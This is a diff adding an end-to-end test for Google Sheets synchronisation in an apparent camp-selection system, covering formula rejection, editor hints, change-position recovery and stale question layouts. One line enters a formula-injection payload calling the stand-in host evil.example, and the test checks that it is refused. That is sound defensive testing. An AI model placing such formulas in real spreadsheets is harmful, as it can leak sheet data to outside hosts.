@@ -354,4 +354,39 @@ describe('Google Workspace — synchronisation (e2e, mocked Google)', () => {
     expect(view.history.length).toBeGreaterThan(3);
     expect((await http().get(`/api/v1/admin/camp-selection/${ids[ctx.ids.studentJunior]}`).set(bearer(student))).status).toBe(403);
   });
+
+  it('integration review fixes: formulas refused, editor hints of other spreadsheets kept, an expired change position recovers, changed questions do not stop the other columns', async () => {
+    const S = ctx.ids.studentSenior;
+    // A formula typed into a text column is refused (never stored, never left live).
+    edit(S, 'Remarks', '=IMPORTXML("http://evil.example","//a")');
+    expect(await runSync()).toMatchObject({ rejected: 1, applied: 0 });
+    expect((await camp(S))!.remarks).not.toContain('IMPORTXML');
+    expect(String(cell(S, 'Sync status'))).toContain('Formulas are not accepted');
+    // A run consumes only its own spreadsheet's editor hints.
+    await p().googleEditorHint.create({ data: { spreadsheetId: 'another-spreadsheet', email: 'x@rwandaolympiadfoundation.org', receivedAt: new Date(Date.now() - 60_000) } });
+    await runSync();
+    expect(await p().googleEditorHint.count({ where: { spreadsheetId: 'another-spreadsheet' } })).toBe(1);
+    // Google refuses the stored change position: detection restarts from now and marks every active spreadsheet.
+    await p().googleSheet.update({ where: { id: sheetId }, data: { dirtyAt: null } });
+    fake.failNext('listChanges', 400, 1);
+    expect(await sync.pollChanges()).toBeGreaterThanOrEqual(1);
+    expect((await p().googleSheet.findUniqueOrThrow({ where: { id: sheetId } })).dirtyAt).not.toBeNull();
+    // The questions no longer match the spreadsheet (an Administrator test correction; simulated through the stored
+    // layout, since a database trigger freezes questions once students submitted): mark columns are left alone, every
+    // other column keeps synchronising.
+    const before = await p().googleSheet.findUniqueOrThrow({ where: { id: sheetId } });
+    const stale = (before.layout as any[]).map((c) => (c.key === 'q1' ? { ...c, maxMarks: 99 } : c));
+    await p().googleSheet.update({ where: { id: sheetId }, data: { layout: stale } });
+    edit(S, 'Q1 (max 10)', 3);
+    edit(S, 'Remarks', 'Still saved');
+    const r = await runSync();
+    expect(r.status).toBe('SUCCEEDED');
+    expect((await camp(S))!.remarks).toBe('Still saved');
+    expect(cell(S, 'Q1 (max 10)')).toBe(3);                                   // neither read nor overwritten
+    expect(await p().googleSyncChange.count({ where: { sheetId, columnKey: 'q1', sheetValue: '3' } })).toBe(0);
+    expect((await p().googleSheet.findUniqueOrThrow({ where: { id: sheetId } })).lastError).toContain('questions changed');
+    await p().googleSheet.update({ where: { id: sheetId }, data: { layout: before.layout as any, lastError: null } });
+    edit(S, 'Q1 (max 10)', '—');
+  });
+
 });
